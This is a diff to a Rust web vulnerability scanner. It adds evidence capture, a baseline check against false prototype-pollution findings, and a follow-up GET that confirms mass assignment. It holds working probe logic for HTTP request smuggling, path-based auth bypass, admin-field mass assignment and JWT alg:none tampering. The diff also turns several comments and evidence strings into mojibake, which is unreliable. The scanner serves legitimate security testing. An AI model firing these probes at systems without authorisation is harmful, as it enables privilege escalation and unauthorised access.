+                            evidence_response: Some(format_probe_response(status, &headers, body_str, 2000)),
                         });
                         return findings;
                     }
@@ -5520,6 +7238,11 @@ async fn check_prototype_pollution(
     let mut urls_to_probe: Vec<&Url> = vec![base_url];
     urls_to_probe.extend(crawled_urls.iter().take(5));
 
+    // Baseline cache: an unmodified fetch per URL, so common client-JS error
+    // strings (typeerror, __proto__ polyfill mentions, etc.) that are already
+    // present on the page don't get misattributed to the payload.
+    let mut baseline_cache: HashMap<String, HashSet<&str>> = HashMap::new();
+
     for url in urls_to_probe {
         for (pp_key, pp_val) in pp_payloads {
             let mut probe = url.clone();
@@ -5528,6 +7251,8 @@ async fn check_prototype_pollution(
             let Ok(resp) = client.get(probe.as_str()).send().await else {
                 continue;
             };
+            let status = resp.status().as_u16();
+            let headers = resp.headers().clone();
             let Ok(bytes) = resp.bytes().await else {
                 continue;
             };
@@ -5549,27 +7274,56 @@ async fn check_prototype_pollution(
                     ),
                     remediation: rule.remediation.clone(),
                     references: rule.references.clone(),
+                    evidence_request: Some(format_probe_request("GET", &probe, None)),
+                    evidence_response: Some(format_probe_response(status, &headers, &body, 2000)),
                 });
                 return findings;
             }
-            for sig in error_sigs {
-                if body_lower.contains(sig) {
-                    findings.push(ScanFinding {
-                        id: rule.id.clone(),
-                        title: rule.title.clone(),
-                        severity: rule.severity.clone(),
-                        confidence: "low".to_string(),
-                        url: probe.to_string(),
-                        parameter: Some((*pp_key).to_string()),
-                        location: "Response body".to_string(),
-                        evidence: format!(
-                            "Possible prototype pollution: error '{sig}' with '{pp_key}={pp_val}'"
-                        ),
-                        remediation: rule.remediation.clone(),
-                        references: rule.references.clone(),
-                    });
-                    return findings;
+
+            let key = url.to_string();
+            if !baseline_cache.contains_key(&key) {
+                let mut present = HashSet::new();
+                if let Ok(baseline_resp) = client.get(url.as_str()).send().await {
+                    if let Ok(baseline_bytes) = baseline_resp.bytes().await {
+                        let baseline_cap = baseline_bytes.len().min(max_body_bytes);
+                        let baseline_lower =
+                            String::from_utf8_lossy(&baseline_bytes[..baseline_cap]).to_lowercase();
+                        for sig in error_sigs {
+                            if baseline_lower.contains(sig) {
+                                present.insert(*sig);
+                            }
+                        }
+                    }
                 }
+                baseline_cache.insert(key.clone(), present);
+            }
+            let baseline_present = baseline_cache.get(&key);
+
+            for sig in error_sigs {
+                if !body_lower.contains(sig) {
+                    continue;
+                }
+                if baseline_present.is_some_and(|present| present.contains(sig)) {
+                    // Already present on the unmodified page — not caused by the payload.
+                    continue;
+                }
+                findings.push(ScanFinding {
+                    id: rule.id.clone(),
+                    title: rule.title.clone(),
+                    severity: rule.severity.clone(),
+                    confidence: "low".to_string(),
+                    url: probe.to_string(),
+                    parameter: Some((*pp_key).to_string()),
+                    location: "Response body".to_string(),
+                    evidence: format!(
+                        "Possible prototype pollution: error '{sig}' with '{pp_key}={pp_val}' (absent from baseline response)"
+                    ),
+                    remediation: rule.remediation.clone(),
+                    references: rule.references.clone(),
+                    evidence_request: Some(format_probe_request("GET", &probe, None)),
+                    evidence_response: Some(format_probe_response(status, &headers, &body, 2000)),
+                });
+                return findings;
             }
         }
     }
@@ -5595,6 +7349,7 @@ async fn check_http_smuggling(client: &Client, base_url: &Url, rule: &Rule) -> V
     };
 
     let status = resp.status().as_u16();
+    let headers = resp.headers().clone();
     let body = resp.text().await.unwrap_or_default();
 
     if body.contains("rulescan-smuggle-probe") {
@@ -5611,13 +7366,19 @@ async fn check_http_smuggling(client: &Client, base_url: &Url, rule: &Rule) -> V
             ),
             remediation: rule.remediation.clone(),
             references: rule.references.clone(),
+            evidence_request: Some(format!(
+                "POST {}\nContent-Length: 0\nTransfer-Encoding: chunked\n\n{}",
+                base_url,
+                sample(&format!("0\r\n\r\n{probe_body}"), 2000)
+            )),
+            evidence_response: Some(format_probe_response(status, &headers, &body, 2000)),
         });
     }
 
     findings
 }
 
-// ── Path-Based Auth Bypass ────────────────────────────────────────────────
+// Ã¢â€â‚¬Ã¢â€â‚¬ Path-Based Auth Bypass Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
 
 async fn check_path_auth_bypass(
     client: &Client,
@@ -5655,7 +7416,7 @@ async fn check_path_auth_bypass(
         "/actuator/env",
     ];
 
-    // (suffix, description) — appended after the protected path
+    // (suffix, description) Ã¢â‚¬â€ appended after the protected path
     let bypass_variants: &[(&str, &str)] = &[
         ("//", "double-slash path segment"),
         ("/./", "dot-segment normalization"),
@@ -5693,6 +7454,7 @@ async fn check_path_auth_bypass(
             if status != 200 {
                 continue;
             }
+            let headers = resp.headers().clone();
             let body = resp.text().await.unwrap_or_default();
             let cap = body.len().min(max_body_bytes);
             let snippet = &body[..cap];
@@ -5708,13 +7470,15 @@ async fn check_path_auth_bypass(
                 confidence: "high".to_string(),
                 url: bypass_url.clone(),
                 parameter: Some((*desc).to_string()),
-                location: format!("{protected_path} → {protected_path}{variant}"),
+                location: format!("{protected_path} Ã¢â€ â€™ {protected_path}{variant}"),
                 evidence: format!(
-                    "Auth bypass ({desc}): {protected_path} → {base_status} (blocked), {protected_path}{variant} → 200 ({} bytes)",
+                    "Auth bypass ({desc}): {protected_path} Ã¢â€ â€™ {base_status} (blocked), {protected_path}{variant} Ã¢â€ â€™ 200 ({} bytes)",
                     snippet.len()
                 ),
                 remediation: rule.remediation.clone(),
                 references: rule.references.clone(),
+                evidence_request: Some(format!("Control: GET {canonical_url}\nProbe: GET {bypass_url}")),
+                evidence_response: Some(format_probe_response(status, &headers, snippet, 2000)),
             });
             return findings;
         }
@@ -5725,9 +7489,11 @@ async fn check_path_auth_bypass(
         if let Ok(resp) = client.get(&upper_url).send().await {
             let status = resp.status().as_u16();
             if status == 200 {
+                let headers = resp.headers().clone();
                 let body = resp.text().await.unwrap_or_default();
                 let cap = body.len().min(max_body_bytes);
-                if body[..cap].len() > 100 {
+                let snippet = &body[..cap];
+                if snippet.len() > 100 {
                     findings.push(ScanFinding {
                         id: rule.id.clone(),
                         title: rule.title.clone(),
@@ -5737,10 +7503,12 @@ async fn check_path_auth_bypass(
                         parameter: Some("case-insensitive path".to_string()),
                         location: format!("{protected_path} vs {upper_path}"),
                         evidence: format!(
-                            "Case-sensitivity bypass: {protected_path} → {base_status} (blocked), {upper_path} → 200"
+                            "Case-sensitivity bypass: {protected_path} Ã¢â€ â€™ {base_status} (blocked), {upper_path} Ã¢â€ â€™ 200"
                         ),
                         remediation: rule.remediation.clone(),
                         references: rule.references.clone(),
+                        evidence_request: Some(format!("Control: GET {canonical_url}\nProbe: GET {upper_url}")),
+                        evidence_response: Some(format_probe_response(status, &headers, snippet, 2000)),
                     });
                     return findings;
                 }
@@ -5751,7 +7519,7 @@ async fn check_path_auth_bypass(
     findings
 }
 
-// ── Mass Assignment Probe ─────────────────────────────────────────────────
+// Ã¢â€â‚¬Ã¢â€â‚¬ Mass Assignment Probe Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
 
 async fn check_mass_assignment(
     client: &Client,
@@ -5798,7 +7566,7 @@ async fn check_mass_assignment(
     ];
 
     let mut endpoints: Vec<String> = Vec::new();
-    // From crawled URLs — API paths
+    // From crawled URLs Ã¢â‚¬â€ API paths
     for url in crawled_urls {
         let p = url.path().to_lowercase();
         if p.starts_with("/api/")
@@ -5849,21 +7617,52 @@ async fn check_mass_assignment(
             let body_str = &body[..cap];
             let body_lower = body_str.to_lowercase();
 
-            // Marker reflected → server accepted our injected fields
+            // Marker reflected -> server accepted our injected fields, but an
+            // echo alone does not prove persistence (some APIs echo the request
+            // body back as confirmation without applying extra fields), so
+            // confirm with a follow-up GET before treating this as high confidence.
             if body_str.contains(marker) {
+                let mut confirmed_persisted = false;
+                if let Ok(follow_resp) = client.get(endpoint.as_str()).send().await {
+                    if let Ok(follow_bytes) = follow_resp.bytes().await {
+                        let follow_body = String::from_utf8_lossy(
+                            &follow_bytes[..follow_bytes.len().min(max_body_bytes)],
+                        )
+                        .to_lowercase();
+                        confirmed_persisted = follow_body.contains("\"role\":\"admin\"")
+                            || follow_body.contains("\"isadmin\":true")
+                            || follow_body.contains("\"is_admin\":true")
+                            || follow_body.contains("\"admin\":true");
+                    }
+                }
+                let (confidence, evidence) = if confirmed_persisted {
+                    (
+                        "high",
+                        format!(
+                            "Mass assignment: marker field 'role_check={marker}' reflected in response and admin role confirmed persisted via follow-up GET (HTTP {status})"
+                        ),
+                    )
+                } else {
+                    (
+                        "medium",
+                        format!(
+                            "Mass assignment: marker field 'role_check={marker}' echoed back in response (HTTP {status}), but a follow-up GET did not confirm the privilege fields were actually persisted - verify manually before treating as confirmed"
+                        ),
+                    )
+                };
                 findings.push(ScanFinding {
                     id: rule.id.clone(),
                     title: rule.title.clone(),
                     severity: rule.severity.clone(),
-                    confidence: "high".to_string(),
+                    confidence: confidence.to_string(),
                     url: endpoint.clone(),
                     parameter: Some(format!("{method} /role,isAdmin,admin")),
                     location: "JSON request body".to_string(),
-                    evidence: format!(
-                        "Mass assignment: marker field 'role_check={marker}' reflected in response — server accepted injected privilege fields (HTTP {status})"
-                    ),
+                    evidence,
                     remediation: rule.remediation.clone(),
                     references: rule.references.clone(),
+                    evidence_request: Some(format!("{method} {endpoint}\n\n{payload_str}")),
+                    evidence_response: Some(format!("HTTP {status}\n\n{}", sample(body_str, 2000))),
                 });
                 return findings;
             }
@@ -5884,11 +7683,16 @@ async fn check_mass_assignment(
                     parameter: Some(format!("{method} /role,isAdmin")),
                     location: "JSON response body".to_string(),
                     evidence: format!(
-                        "Possible mass assignment: {method} with admin role fields → HTTP {status}, response contains privileged role indicator: {}",
+                        "Possible mass assignment: {method} with admin role fields Ã¢â€ â€™ HTTP {status}, response contains privileged role indicator: {}",
                         sample(body_str, 150)
                     ),
                     remediation: rule.remediation.clone(),
                     references: rule.references.clone(),
+                    evidence_request: Some(format!("{method} {endpoint}\n\n{payload_str}")),
+                    evidence_response: Some(format!(
+                        "HTTP {status}\n\n{}",
+                        sample(body_str, 2000)
+                    )),
                 });
                 return findings;
             }
@@ -5916,10 +7720,17 @@ async fn check_mass_assignment(
                         parameter: Some(format!("{method} /role,isAdmin,permissions")),
                         location: "HTTP status differential".to_string(),
                         evidence: format!(
-                            "Mass assignment auth bypass: empty body → {check_status}, body with privilege fields (role=admin,isAdmin=true) → {status}"
+                            "Mass assignment auth bypass: empty body Ã¢â€ â€™ {check_status}, body with privilege fields (role=admin,isAdmin=true) Ã¢â€ â€™ {status}"
                         ),
                         remediation: rule.remediation.clone(),
                         references: rule.references.clone(),
+                        evidence_request: Some(format!(
+                            "Control: {method} {endpoint}\n{{}}\n\nPayload: {method} {endpoint}\n\n{payload_str}"
+                        )),
+                        evidence_response: Some(format!(
+                            "Control -> HTTP {check_status}\nPayload -> HTTP {status}\n\n{}",
+                            sample(body_str, 2000)
+                        )),
                     });
                     return findings;
                 }
@@ -5930,7 +7741,7 @@ async fn check_mass_assignment(
     findings
 }
 
-// ── JWT Role / Permission Claim Tampering ─────────────────────────────────
+// Ã¢â€â‚¬Ã¢â€â‚¬ JWT Role / Permission Claim Tampering Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
 
 async fn check_jwt_role_tamper(
     client: &Client,
@@ -6005,7 +7816,7 @@ async fn check_jwt_role_tamper(
 
         let new_payload_b64 = base64_url_encode(payload.to_string().as_bytes());
 
-        // Technique A: alg:none — no signature required
+        // Technique A: alg:none Ã¢â‚¬â€ no signature required
         let none_header = base64_url_encode(b"{\"alg\":\"none\",\"typ\":\"JWT\"}");
         let tampered_none = format!("{none_header}.{new_payload_b64}.");
 
@@ -6037,6 +7848,7 @@ async fn check_jwt_role_tamper(
             };
 
             let status = resp.status().as_u16();
+            let headers = resp.headers().clone();
             let body = resp.text().await.unwrap_or_default();
             let cap = body.len().min(max_body_bytes);
             let body_str = &body[..cap];
@@ -6062,6 +7874,11 @@ async fn check_jwt_role_tamper(
                     ),
                     remediation: rule.remediation.clone(),
                     references: rule.references.clone(),
+                    evidence_request: Some(format!(
+                        "GET {}\nAuthorization: Bearer <tampered JWT>\nTechnique: {technique}",
+                        url
+                    )),
+                    evidence_response: Some(format_probe_response(status, &headers, body_str, 2000)),
                 });
                 return findings;
             }
